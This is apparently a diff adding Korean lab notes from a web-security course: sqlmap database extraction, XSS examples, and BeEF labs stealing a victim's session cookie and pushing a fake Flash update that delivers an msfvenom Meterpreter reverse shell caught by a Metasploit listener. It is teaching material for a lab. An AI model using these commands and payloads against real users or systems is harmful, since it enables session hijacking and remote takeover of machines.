@@ -180,7 +180,7 @@
   - 결제 금액(`payM`), 배송비(`transM`), 포인트 차감액(`useP`)은 클라이언트에서 넘어온 값을 신뢰하지 말고 **서버 측 DB의 실제 상품 가격과 보유 잔액을 기준으로 재계산**해야 합니다.
   - `useP` 파라미터가 반드시 `0` 이상의 정수이며 사용자의 현재 보유 마일리지 이하인지 서버에서 엄격하게 검증해야 합니다.
 
-## 11. 파일 업로드 취약점 — 클라이언트 측(JavaScript) 확장자 검증 우회 (1/2)
+## 11. 파일 업로드 취약점 — 클라이언트 측(JavaScript) 확장자 검증 우회 (1/2)''''''''''''''''''''''''''''''''''''''''''''''''''''''''''''''''
 
 ### 1) 웹셸(`.php`) 직접 업로드 시도 및 차단 확인
 
@@ -291,8 +291,6 @@
 - **파일명 난수화 및 경로 분리:** 업로드된 파일명을 무작위 문자열로 변경해 저장하고, 웹 루트 외부에 저장하여 URL로 직접 접근·실행할 수 없게 합니다.
 - **실행 권한 제거:** 업로드 디렉터리에 대해 웹 서버(Apache/Nginx)의 스크립트(PHP 등) 실행 권한을 비활성화합니다.
 
-
-
 ## 11. MySQL 기본 구조 및 SQL Injection 사전 지식 (bee-box)
 
 ### 1) MySQL 접속 및 데이터베이스 목록 확인
@@ -374,3 +372,209 @@ sudo sqlmap -u "http://192.168.219.130/bWAPP/sqli_4.php?title=iron+man&action=se
 - SQLMap이 자동으로 Boolean-Based Blind SQL Injection을 수행해 총 5개의 데이터베이스 목록을 추출했습니다.
 - **추출 결과:** `bWAPP`, `drupageddon`, `gmshop`, `information_schema`, `mysql` — 앞서 `bee-box`의 MySQL CLI에서 `show databases;`로 직접 확인했던 결과와 정확히 일치합니다.
 - *(※ 추출된 데이터는 `/root/.local/share/sqlmap/output/192.168.219.130` 경로에 텍스트 파일로 자동 저장되며, `--threads` 옵션을 주면 병렬 처리로 더 빠르게 추출할 수 있습니다.)*
+
+
+
+## 14. XSS (Cross-Site Scripting) 개요 및 대응
+
+### 1) XSS 공격 유형 (영향)
+
+- **세션 하이재킹** (세션 재사용 공격)
+- **악성코드 배포**
+- **피싱 사이트 유도**
+- **CSRF 공격과 연계하여 데이터 수정 등**
+
+### 2) Stored XSS (저장형 XSS)
+
+- 악성 스크립트가 **서버에 저장**되어 여러 사용자에게 전파되는 XSS 공격입니다.
+- **작동 방식:**
+  1. 공격자가 악성 스크립트를 서버에 저장
+  2. 서버가 해당 스크립트를 포함한 콘텐츠를 사용자에게 전달
+  3. 사용자의 브라우저에서 스크립트가 실행됨
+- **예시:** 공격자가 게시판에 악성 스크립트를 포함한 댓글을 작성하고, 다른 사용자가 해당 댓글을 볼 때 스크립트가 실행되어 세션 쿠키를 탈취
+
+```html
+<!-- 댓글 작성 시 아래와 같은 스크립트 삽입 -->
+<script>alert('XSS');</script>
+```
+
+### 3) Reflected XSS (반사형 XSS)
+
+- 악성 스크립트가 **즉시 반사**되어 실행되는 XSS 공격입니다.
+- **작동 방식:**
+  1. 공격자가 악성 URL을 생성
+  2. 사용자가 해당 URL을 클릭
+  3. 서버가 악성 스크립트를 포함한 응답을 즉시 반사
+  4. 사용자의 브라우저에서 스크립트가 실행됨
+- **예시:** 공격자가 이메일에 악성 링크를 삽입하고, 사용자가 링크를 클릭할 때 악성 스크립트가 실행
+
+```text
+http://example.com/search?q=<script>alert('XSS');</script>
+```
+
+### 4) HTML Entity 치환 표 (XSS 대응 기본)
+
+| 변환 대상 (Original) |   변환 값 (HTML Entity)   | 설명                                |
+| :------------------: | :------------------------: | :---------------------------------- |
+|        `<`        |          `&lt;`          | 태그의 시작을 방지 (Less Than)      |
+|        `>`        |          `&gt;`          | 태그의 끝을 방지 (Greater Than)     |
+|        `&`        |         `&amp;`         | 엔티티 참조의 혼동 방지             |
+|        `"`        |         `&quot;`         | 속성값 구분자 무력화 (Double Quote) |
+|        `'`        | `&#x27;` 또는 `&apos;` | 속성값 구분자 무력화 (Single Quote) |
+|        `/`        |         `&#x2F;`         | 태그 닫기 방지 (Forward Slash)      |
+|        `(`        |         `&#40;`         | 함수 호출 스크립트 방지             |
+|        `)`        |         `&#41;`         | 함수 호출 스크립트 방지             |
+|        `#`        |         `&#35;`         | 기타 인코딩 우회 방지               |
+
+### 5) 참고 자료
+
+- [PortSwigger XSS Cheat Sheet](https://portswigger.net/web-security/cross-site-scripting/cheat-sheet)
+- [OWASP XSS Filter Evasion Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html)
+- [PortSwigger Cross-Site Scripting Research](https://portswigger.net/research/cross-site-scripting-research)
+
+
+
+## 15. OWASP Top 10 (2021 vs 2025) 및 웹 취약점 평가 항목
+
+### 1) OWASP Top 10 변화 추이 (2021 → 2025)
+
+![OWASP Top 10 2021 vs 2025 비교](/assets/img/3일차1.webp)
+
+- **`A01:2025-Broken Access Control`:** 2021년에 이어 2025년에도 1위를 유지하며, 기존 `A10:2021-SSRF`가 접근 제어 영역으로 통합되었습니다.
+- **`A05:2025-Injection` (XSS 포함):** 2021년 3위(`A03:2021-Injection`)에서 2025년 5위로 조정되었으나, **XSS(Cross-Site Scripting)**와 **SQL Injection**은 여전히 핵심 위험 항목으로 관리됩니다.
+- **신규 추가 항목 (`New`):**
+  - `A03:2025-Software Supply Chain Failures*` (소프트웨어 공급망 실패)
+  - `A10:2025-Mishandling of Exceptional Conditions` (예외 상황 부적절 처리)
+
+### 2) 주요 정보통신기반시설 Web Application 취약점 분석·평가 항목
+
+![웹 취약점 분석 평가 항목 표](/assets/img/3일차2.webp)
+
+- 국내 웹 취약점 진단 기준에서 **크로스사이트 스크립트(`XS`)**는 **중요도 `상`**으로 분류되는 핵심 점검 항목입니다.
+- 그 외에도 코드 인젝션(`CI`), SQL 인젝션(`SI`), CSRF(`CF`), SSRF(`SF`), 불충분한 권한 검증(`IN`), 악성 파일 업로드(`FU`) 등이 모두 중요도 `상`으로 관리됩니다.
+
+---
+
+## 16. 실습 환경 사전 설정 (Windows 7 Victim VM)
+
+BeEF 및 XSS 실습 중 가상머신 환경이 자동으로 변경되거나 절전 모드로 전환되는 것을 방지하기 위해 사전 설정을 진행합니다.
+
+### 1) Windows Update 자동 업데이트 비활성화
+
+![Windows Update 검색](/assets/img/3일차3.webp)
+![Windows Update 설정 변경 메뉴](/assets/img/3일차4.webp)
+![자동 업데이트 사용 안 함 설정](/assets/img/3일차5.webp)
+
+- 시작 메뉴에서 `update` 검색 → **`Windows Update`** → **`Change settings`**로 이동합니다.
+- `Important updates` 옵션을 **`Never check for updates (not recommended)`**로 변경한 뒤 `OK`를 눌러 저장합니다.
+
+### 2) 디스플레이 끄기 및 절전 모드 해제
+
+![절전 모드 설정 검색](/assets/img/3일차6.webp)
+![전원 옵션 Never 설정](/assets/img/3일차7.webp)
+
+- 시작 메뉴에서 `sleep` 검색 → **`Change when the computer sleeps`**로 이동합니다.
+- `Turn off the display`와 `Put the computer to sleep`을 모두 **`Never`**로 변경하고 `Save changes`를 클릭합니다.
+
+---
+
+## 17. BeEF (Browser Exploitation Framework) 설치 및 실행
+
+### 1) Kali Linux에서 `beef-xss` 설치
+
+![beef-xss 설치 명령](/assets/img/3일차8.webp)
+
+```bash
+sudo apt update
+sudo apt install beef-xss -y
+```
+
+### 2) BeEF 서비스 시작 및 웹 콘솔 접속
+
+![beef-xss-start 실행 및 Web UI](/assets/img/3일차9.webp)
+
+```bash
+sudo beef-xss-start
+```
+
+- 실행 후 브라우저에서 `[http://127.0.0.1:3000/ui/panel](http://127.0.0.1:3000/ui/panel)`에 접속하면 BeEF(`v0.5.4.0`) 관리 패널이 열립니다.
+- *(※ 최초 실행 시 기본 비밀번호인 `beef` 외의 새 비밀번호를 설정해야 합니다.)*
+
+### 3) Hooked Browsers (감염된 브라우저) 상세 정보 확인
+
+![BeEF Hooked Browsers 상세 정보](/assets/img/3일차10.webp)
+
+- 피해자 브라우저가 악성 스크립트(`hook.js`)를 로드하면 좌측 `Hooked Browsers` 목록(`Online Browsers` / `Offline Browsers`)에 등록됩니다.
+  - 예: `192.168.219.128` (Firefox / Linux), `192.168.219.131` (IE / Windows)
+- **`Details` 탭**에서는 `webgl`, `websocket`, `webworker`, `flash`, `activex` 지원 여부 등 피해자 브라우저의 세부 환경 정보를 실시간으로 파악할 수 있습니다.
+
+
+
+## 18. BeEF를 이용한 세션 쿠키 탈취 (`Get Cookie`)
+
+### 1) `Get Cookie` 모듈 실행
+
+![BeEF Get Cookie 모듈 실행](/assets/img/3일차11.webp)
+
+- `Hooked Browsers`에서 온라인 상태인 피해자 브라우저(`192.168.219.131`)를 선택합니다.
+- 상단 **`Commands`** 탭 → 검색창에 `cookie` 입력 → `Browser` → `Hooked Domain` → **`Get Cookie`** 모듈을 선택한 뒤 우측 하단의 **`Execute`** 버튼을 클릭합니다.
+
+### 2) 탈취된 세션 쿠키(`PHPSESSID`) 확인
+
+![탈취된 세션 쿠키 확인](/assets/img/3일차12.webp)
+
+- `Module Results History`에 실행된 명령(`command 1`)을 클릭하면 우측 **`Command results`** 창에 피해자의 현재 세션 쿠키가 그대로 출력됩니다.
+- **탈취 결과 예시:**
+  ```text
+  cookie=PHPSESSID=df0d7971daac954...; BEEFHOOK=LQ3NCvUx0YMb2MgJ4M...
+  ```
+- **공격 영향:** 탈취한 `PHPSESSID`를 공격자 브라우저 쿠키에 삽입하면 별도의 로그인 절차 없이 피해자 계정으로 세션을 가로채는 **세션 하이재킹(Session Hijacking)**이 가능합니다. *(※ `HttpOnly` 플래그가 설정된 쿠키는 JavaScript로 접근할 수 없어 탈취를 방어할 수 있습니다.)*
+
+---
+
+## 19. BeEF + Metasploit 연동 — 가짜 Flash 업데이트(`Fake Flash Update`) 악성코드 유포
+
+### 1) `msfvenom`으로 페이로드(`flash.exe`) 생성 및 HTTP 서버 구동
+
+![msfvenom 페이로드 생성 및 HTTP 서버 실행](/assets/img/3일차13.webp)
+
+- Kali Linux 터미널에서 Windows용 Meterpreter 리버스 셸 페이로드(`flash.exe`, 크기 73,802 bytes)를 생성합니다.
+  ```bash
+  sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.219.128 LPORT=9999 -f exe > flash.exe
+  ```
+- 생성된 파일을 피해자가 다운로드할 수 있도록 Python 간이 HTTP 서버(`8000`번 포트)를 실행합니다.
+  ```bash
+  python -m http.server
+  ```
+- 브라우저에서 `[http://192.168.219.128:8000](http://192.168.219.128:8000)`에 접속해 `flash.exe`의 링크 주소를 복사(`Copy Link`)해 둡니다.
+
+### 2) BeEF `Fake Flash Update` 모듈 설정 및 실행
+
+![BeEF Fake Flash Update 모듈 설정](/assets/img/3일차14.webp)
+
+- `Commands` 탭 → `Social Engineering` → **`Fake Flash Update`** 모듈을 선택합니다.
+- 아래와 같이 이미지 경로와 악성코드 다운로드 경로를 입력한 뒤 **`Execute`**를 클릭합니다.
+  - **`Image`:** `[http://192.168.219.128:3000/adobe/flash_update.png](http://192.168.219.128:3000/adobe/flash_update.png)`
+  - **`Payload URI`:** `[http://192.168.219.128:8000/flash.exe](http://192.168.219.128:8000/flash.exe)`
+
+### 3) Metasploit 리스너(`multi/handler`) 대기
+
+![Metasploit multi/handler 대기](/assets/img/3일차15.webp)
+
+```bash
+msf6 > use exploit/multi/handler
+msf6 exploit(multi/handler) > set LHOST 192.168.219.128
+msf6 exploit(multi/handler) > set LPORT 9999
+msf6 exploit(multi/handler) > set PAYLOAD windows/meterpreter/reverse_tcp
+msf6 exploit(multi/handler) > exploit
+```
+
+- 공격자 PC(`192.168.219.128:9999`)에서 피해자가 `flash.exe`를 실행해 연결해 올 때까지 리스너를 열어 대기합니다.
+
+### 4) 피해자 PC(Windows 7 / IE) 다운로드 및 실행 유도
+
+![IE SmartScreen Filter 경고](/assets/img/3일차16.webp)
+![SmartScreen More Options Run anyway](/assets/img/3일차17.webp)
+
+- 피해자 브라우저에 가짜 Adobe Flash Player 업데이트 알림이 표시되어 `flash.exe`를 다운로드합니다.
+- Internet Explorer의 SmartScreen Filter가 `"flash.exe is not commonly downloaded and could harm your computer."` 경고를 띄우지만, **`Actions`** → **`More Options`** → **`Run anyway`**를 클릭해 실행하면 공격자의 Metasploit으로 Meterpreter 세션이 연결됩니다.
